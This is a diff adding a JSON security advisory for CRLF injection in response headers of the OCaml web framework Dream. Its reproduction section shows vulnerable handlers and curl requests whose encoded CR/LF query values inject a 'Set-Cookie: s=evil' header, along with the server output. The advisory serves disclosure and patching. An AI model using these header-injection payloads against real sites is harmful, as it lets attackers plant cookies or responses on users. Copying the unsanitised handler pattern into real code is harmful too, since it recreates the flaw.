@@ -1,0 +1,18 @@
+{
+  "id": "OSEC-2026-31",
+  "published": "2026-12-17T13:15:00",
+  "modified": "2026-12-17T13:45:03.884784",
+  "details": "Dream 1.0.0 and earlier writes response header names and values to the wire\nwithout rejecting CR, LF, NUL or other control characters. Applications that\npassed untrusted input to `Dream.respond ~headers`, `Dream.response ~headers`,\n`Dream.add_header`, `Dream.set_header`, `Dream.redirect` (the `Location`\nheader) or `Dream.set_cookie ~encrypt:false` (the `Set-Cookie` header) can\ninject arbitrary headers or a response body over HTTP/1.1.\n\n## Reproduction\n\nVia a generic response-header:\n\n```ocaml\nlet () = Dream.run @@ fun req ->\n  let value = Option.value ~default:\"/\" (Dream.query req \"v\") in\n  Dream.respond ~headers:[\"X-Demo\", value] \"ok\"\n```\n\n```bash\n$ curl -i 'http://localhost:8080/?v=a%0D%0ASet-Cookie:%20s=evil'\nHTTP/1.1 200 OK\nX-Demo: a\nSet-Cookie: s=evil\n...\n```\n\nVia the redirect helper:\n\n```ocaml\nlet () = Dream.run @@ fun req ->\n  Dream.redirect req (Option.value ~default:\"/\" (Dream.query req \"next\"))\n```\n\n```bash\n$ curl -i 'http://localhost:8080/?next=/a%0D%0ASet-Cookie:%20s=evil'\nHTTP/1.1 303 See Other\nLocation: /a\nSet-Cookie: s=evil\n```\n\nVia `Dream.set_cookie ~encrypt:false`:\n\n```ocaml\nlet () = Dream.run @@ fun req ->\n  let value = Option.value ~default:\"x\" (Dream.query req \"v\") in\n  let response = Dream.response \"ok\" in\n  Dream.set_cookie ~encrypt:false response req \"demo\" value;\n  Lwt.return response\n```\n\n```bash\n$ curl -i 'http://localhost:8080/?v=a%0D%0ASet-Cookie:%20s=evil'\nHTTP/1.1 200 OK\nSet-Cookie: demo=a\nSet-Cookie: s=evil; Path=/; HttpOnly; SameSite=Lax\n...\n```\n\n## Timeline\n\n- 2026-12-01 Initial report of the issue\n- 2026-12-09 Merged patches into the main branch\n- 2026-12-15 Release of dream 1.0.1 and 2.0.0",
+  "summary": "CRLF injection in response headers",
+  "severity": [
+    {
+      "type": "CVSS_V3",
+      "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+    }
+  ],
+  "repo_url": "https://github.com/camlworks/dream",
+  "cwes": [],
+  "commits": [
+    "eeb2bf5b7b299a47ea74f219d97c5dedf1b0e801"
+  ]
+}
